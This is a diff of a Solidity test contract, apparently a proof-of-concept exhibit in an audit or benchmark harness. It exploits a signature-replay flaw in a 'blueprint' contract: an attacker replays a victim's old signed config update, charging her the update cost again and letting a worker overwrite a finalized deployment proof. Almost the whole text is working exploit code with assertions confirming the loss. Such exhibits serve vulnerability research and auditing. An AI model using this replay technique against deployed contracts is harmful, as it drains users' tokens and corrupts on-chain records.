@@ -3,94 +3,94 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_112_L15_r1 is ExhibitHarness {
-    uint256 internal constant ALICE_PK = 0xA11CE;
-    uint256 internal constant UPDATE_COST = 100;
-    address internal alice;
-    address internal bob = address(0xB0B);
+    uint256 private constant PK_ALICE = 0xA11CE;
+    uint256 private constant PK_BOB = 0xB0B;
+    uint256 private constant UPDATE_COST = 100e18;
+    string private constant SIGNING_SERVER = "app.crestal.network";
 
     function exploit() internal override {
-        alice = vm.addr(ALICE_PK);
+        address alice = vm.addr(PK_ALICE);
+        address bob = vm.addr(PK_BOB);
 
-        _setupPayment();
-        _fundAlice();
+        mockToken.mint(alice, 1000e18);
 
         _victim(alice);
         _attacker(bob);
         _protocol(address(blueprint));
-
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
         _impact("cond_admin_action", 1);
 
-        bytes32 pid = keccak256("exploit-project");
-        bytes32 req = _createAgent(pid);
+        uint256 aliceInitial = mockToken.balanceOf(alice);
 
-        _submitProof(pid, req, "proof1");
-        assertEq(_statusOf(req), 5, "expected GeneratedProof before first update");
+        bytes32 pid = keccak256("L15-project");
+        _configurePayment();
+        bytes32 requestID = _createAgent(alice, pid);
+        _workerPickup(requestID, pid);
 
-        bytes memory sig = _signUpdate(pid, "config1");
+        bytes memory sig1 = _signUpdate(PK_ALICE, pid, "config1");
+        _relayUpdate(alice, pid, requestID, "config1", sig1);
+        _workerSubmitProof(pid, requestID, "proof1");
+        assertEq(blueprint.getDeploymentProof(requestID), "proof1", "proof1 not set");
 
-        // Alice's legitimate signed update.
-        vm.prank(alice);
-        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), pid, req, "config1", sig);
-        assertEq(_statusOf(req), 2, "first update did not reset to Pickup");
+        // Admin state change: upgrade the project after proof generation.
+        blueprint.upgradeProject(pid);
 
-        // Worker finalizes again so the replay targets GeneratedProof.
-        _submitProof(pid, req, "proof2");
-        assertEq(_statusOf(req), 5, "expected GeneratedProof before replay");
-
-        uint256 balBefore = mockToken.balanceOf(alice);
-
-        // Bob replays Alice's old signature.
+        uint256 beforeReplay = mockToken.balanceOf(alice);
         vm.prank(bob);
-        blueprint.updateWorkerDeploymentConfigWithSig(address(mockToken), pid, req, "config1", sig);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), pid, requestID, "config1", sig1
+        );
 
-        assertEq(mockToken.balanceOf(alice), balBefore - UPDATE_COST, "replay did not charge victim again");
-        assertEq(_statusOf(req), 2, "replay did not reset status to Pickup");
+        assertEq(mockToken.balanceOf(alice), beforeReplay - UPDATE_COST, "replay did not charge update cost");
+        assertEq(mockToken.balanceOf(alice), aliceInitial - 2 * UPDATE_COST, "unexpected total loss");
 
-        // Worker can overwrite the finalized proof after replay.
-        _submitProof(pid, req, "proof3");
-        assertEq(blueprint.getDeploymentProof(req), "proof3", "proof not overwritten after replay");
-
-        // Owner recovery path does not clear the persisted deployment proof.
-        blueprint.resetAgentCreationStatus(alice, 0);
-        assertEq(blueprint.getDeploymentProof(req), "proof3", "admin reset unexpectedly cleared proof");
+        // Replay reset GeneratedProof -> Pickup, so worker can overwrite proof.
+        _workerSubmitProof(pid, requestID, "oldProof");
+        assertEq(blueprint.getDeploymentProof(requestID), "oldProof", "proof not overwritten");
     }
 
-    function _setupPayment() private {
+    function _configurePayment() private {
         blueprint.addPaymentAddress(address(mockToken));
         blueprint.setCreateAgentTokenCost(address(mockToken), 0);
         blueprint.setUpdateCreateAgentTokenCost(address(mockToken), UPDATE_COST);
     }
 
-    function _fundAlice() private {
-        mockToken.mint(alice, 1000);
-        vm.prank(alice);
-        mockToken.approve(address(blueprint), 1000);
+    function _createAgent(address alice, bytes32 pid) private returns (bytes32 requestID) {
+        vm.startPrank(alice);
+        mockToken.approve(address(blueprint), type(uint256).max);
+        requestID = blueprint.createAgentWithToken(
+            pid, "base64Proposal", address(0), "serverURL", address(mockToken)
+        );
+        vm.stopPrank();
     }
 
-    function _createAgent(bytes32 pid) private returns (bytes32 req) {
-        vm.prank(alice);
-        req = blueprint.createAgentWithToken(pid, "proposal", workerAddress, "server", address(mockToken));
-    }
-
-    function _submitProof(bytes32 pid, bytes32 req, string memory proof) private {
+    function _workerPickup(bytes32 requestID, bytes32 pid) private {
         vm.prank(workerAddress);
-        blueprint.submitProofOfDeployment(pid, req, proof);
+        blueprint.submitDeploymentRequest(pid, requestID);
     }
 
-    function _signUpdate(bytes32 pid, string memory cfg) private view returns (bytes memory) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, cfg, "app.crestal.network");
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(ALICE_PK, digest);
+    function _signUpdate(uint256 pk, bytes32 pid, string memory config) private view returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, config, SIGNING_SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
         return abi.encodePacked(r, s, v);
     }
 
-    function _statusOf(bytes32 req) private view returns (uint8 st) {
-        (bool ok, bytes memory data) = address(blueprint).staticcall(
-            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", req)
+    function _relayUpdate(
+        address caller,
+        bytes32 pid,
+        bytes32 requestID,
+        string memory config,
+        bytes memory sig
+    ) private {
+        vm.prank(caller);
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), pid, requestID, config, sig
         );
-        require(ok, "status call failed");
-        (uint256 raw, ) = abi.decode(data, (uint256, address));
-        st = uint8(raw);
+    }
+
+    function _workerSubmitProof(bytes32 pid, bytes32 requestID, string memory proof) private {
+        vm.prank(workerAddress);
+        blueprint.submitProofOfDeployment(pid, requestID, proof);
     }
 }
